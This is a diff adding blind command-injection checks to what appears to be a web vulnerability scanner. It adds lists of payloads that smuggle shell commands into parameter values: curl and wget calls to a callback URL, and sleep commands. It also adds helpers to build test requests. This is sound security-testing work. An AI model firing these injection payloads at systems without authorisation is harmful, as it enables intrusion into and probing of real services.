@@ -39,6 +39,9 @@ def token() -> Tuple[str, str]:
     return marker, f'{marker[:cut]}$(){marker[cut:]}'
 
 
+SLEEP_SECONDS = 5
+
+
 def payloads(spelled: str) -> List[str]:
     """
     Values that, after a separator, ask the shell to echo the marker. Each
@@ -53,6 +56,64 @@ def payloads(spelled: str) -> List[str]:
         f'"; echo {spelled}; "',
         f"'; echo {spelled}; '",
     ]
+
+
+def oob_payloads(url: str) -> List[str]:
+    """
+    Values that, after a separator, ask the shell to fetch a URL. When the
+    URL is a one-time callback, a request reaching it proves the value ran as
+    a command even though the answer shows nothing (blind command injection).
+    """
+
+    return [
+        f'; curl -s {url}',
+        f'| curl -s {url}',
+        f'& curl -s {url}',
+        f'`curl -s {url}`',
+        f'$(curl -s {url})',
+        f'; wget -q -O- {url}',
+    ]
+
+
+def sleep_payloads(seconds: int = SLEEP_SECONDS) -> List[str]:
+    """
+    Values that, after a separator, ask the shell to wait. A value that
+    answers slowly only for these, and quickly for a harmless control, ran as
+    a command even with no output and no callback.
+    """
+
+    return [
+        f'; sleep {seconds}',
+        f'| sleep {seconds}',
+        f'& sleep {seconds}',
+        f'`sleep {seconds}`',
+        f'$(sleep {seconds})',
+    ]
+
+
+def points(endpoints: Any, forms: Any, base_url: str, limit: int, form_defaults: Any = None) -> List[Dict[str, Any]]:
+    """
+    The parameters to test, each `{method, parameter, affected_url, point}`,
+    the point ready for `build` with any payload.
+    """
+
+    out: List[Dict[str, Any]] = []
+
+    for point in probe_points(endpoints, forms, base_url, SENTINEL, form_defaults)[:limit]:
+        out.append({
+            'method':       point['method'],
+            'parameter':    point['parameter'],
+            'affected_url': point['url'].replace(SENTINEL, '').split('?', 1)[0],
+            'point':        point,
+        })
+
+    return out
+
+
+def build(point: Dict[str, Any], value: str) -> Dict[str, Any]:
+    """A request that puts `value` in the tested parameter."""
+
+    return _fill(point, value)
 
 
 def _fill(point: Dict[str, Any], value: str) -> Dict[str, Any]:
